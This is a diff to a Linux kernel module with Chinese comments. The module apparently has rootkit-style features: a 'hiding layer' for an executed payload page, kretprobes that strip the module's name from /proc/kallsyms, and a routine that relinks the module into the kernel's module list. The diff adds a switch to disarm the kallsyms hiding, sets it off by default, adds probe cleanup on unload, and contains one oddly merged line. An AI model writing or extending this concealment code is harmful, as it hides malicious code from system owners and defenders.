@@ -73,6 +73,7 @@ static unsigned long ref_hits;   /* 对照探针 getpid 命中数 */
 static unsigned long bad_size;
 static unsigned long bad_cnt;
 static unsigned long ksym_hits;
+static bool ksym_armed;
 
 /* ioctl: type = 'F', nr 见 FSD_CMD_* */
 #define FSD_CMD_PING    0   /* 返回魔数，证明 fd -> fops -> ioctl 全链通 */
@@ -89,6 +90,7 @@ static unsigned long ksym_hits;
 #define FSD_CMD_BADSTAT  11 /* (bad_cnt<<16)|bad_size：校验拒掉的次数 */
 #define FSD_CMD_KSYMARM  12 /* 装 kallsyms 模块名抹除 */
 #define FSD_CMD_KSYMHITS 13 /* 抹除命中计数 */
+#define FSD_CMD_KSYMOFF  14 /* 卸掉 kallsyms 抹除 kretprobe */
 
 /* ---- 隐藏层：只记录要隐藏掉的地址/特征，具体过滤在各 kprobe 回调里 ---- */
 static unsigned long hide_page;      /* 已执行的 payload 页 base（0 = 无） */
@@ -219,9 +221,17 @@ static long fsd_ioctl(struct file *file, unsigned int cmd, unsigned long arg)
 	case FSD_CMD_BADSTAT:
 		return (int)(bad_size & 0xffff) | ((int)((bad_cnt & 0xffff) << 16));
 	case FSD_CMD_KSYMARM:
-		return fsd_ksym_install();
-	case FSD_CMD_KSYMHITS:
+		return fsd_ksym_install();	case FSD_CMD_KSYMHITS:
 		return (int)(ksym_hits & 0x7fffffff);
+	case FSD_CMD_KSYMOFF:
+		if (ksym_armed) {
+			unregister_kretprobe(&kr_ksym);
+			kr_ksym.entry_handler = NULL;
+			kr_ksym.handler = NULL;
+			ksym_armed = false;
+			pr_info("%s: ksym strip removed (hits=%lu)\n", TAG, ksym_hits);
+		}
+		return 0;
 	case FSD_CMD_TRACKED:
 		/* arg = (pid << 8) | fd，返回 1/0，给用户态确认追踪状态 */
 		return fsd_track_is((int)(arg >> 8), (int)(arg & 0xff)) ? 1 : 0;
@@ -672,7 +682,7 @@ static void fsd_hide_remove(void)
  */
 #define KSYM_ITER_MODNAME_OFF 0xB8UL
 
-static bool ksym_strip_on = true;
+static bool ksym_strip_on;   /* 默认关：s_show 路线已证伪（见下） */
 
 static int fsd_kr_ksym_entry(struct kretprobe_instance *ri, struct pt_regs *regs)
 {
@@ -711,7 +721,14 @@ static int fsd_kr_ksym_ret(struct kretprobe_instance *ri, struct pt_regs *regs)
 }
 
 static struct kretprobe kr_ksym = {
-	.kp = { .symbol_name = "s_show.cfi_jt" },
+	.kp = { .symbol_name = "s_show" },
+	/*
+	 * 实测记录（别重复试）：
+	 *  - s_show 本体：注册成功，entry_handler 零触发
+	 *  - s_show.cfi_jt：注册直接 -22（.cfi_jt 段不可 kprobe）
+	 * 结论：/proc/kallsyms 的行输出路径不是走 s_show 的间接调用。
+	 * 本开关保留但默认关闭，功能待另想办法。
+	 */
 	.entry_handler = NULL,
 	.handler = NULL,
 	.maxactive = 64,
@@ -722,15 +739,26 @@ static int fsd_ksym_install(void)
 {
 	int ret;
 
+	/* 路线已证伪，直接拒，不去碰内核 */
+	if (!ksym_strip_on) {
+		pr_info("%s: ksym strip disabled (path disproved)\n", TAG);
+		return -1;
+	}
+
 	kr_ksym.entry_handler = fsd_kr_ksym_entry;
 	kr_ksym.handler = fsd_kr_ksym_ret;
 	ret = register_kretprobe(&kr_ksym);
 	if (ret) {
 		pr_err("%s: kretprobe s_show %d (give up)\n", TAG, ret);
+		/*
+		 * 失败必须把钩子清掉：否则后续 unregister_kretprobe() 会去操作
+		 * 一个带无效 handler 的结构（本机踩过，设备重启）。
+		 */
 		kr_ksym.entry_handler = NULL;
 		kr_ksym.handler = NULL;
 		return ret;
 	}
+	ksym_armed = true;
 	pr_info("%s: kallsyms strip armed, modname_off=%lx\n",
 		TAG, KSYM_ITER_MODNAME_OFF);
 	return 0;
@@ -911,6 +939,15 @@ static int __init fsd_init(void)
 
 static void __exit fsd_exit(void)
 {
+	/* 必须先拆所有 kprobe/kretprobe，再回链，否则卸载时钩子会指向已释放代码 */
+	if (ksym_armed) {
+		unregister_kretprobe(&kr_ksym);
+		kr_ksym.entry_handler = NULL;
+		kr_ksym.handler = NULL;
+		ksym_armed = false;
+	}
+	unregister_kretprobe(&kr_ref);
+	kr_ref.entry_handler = NULL;
 	fsd_hide_remove();
 	fsd_disarm();
 	fsd_relink_self();
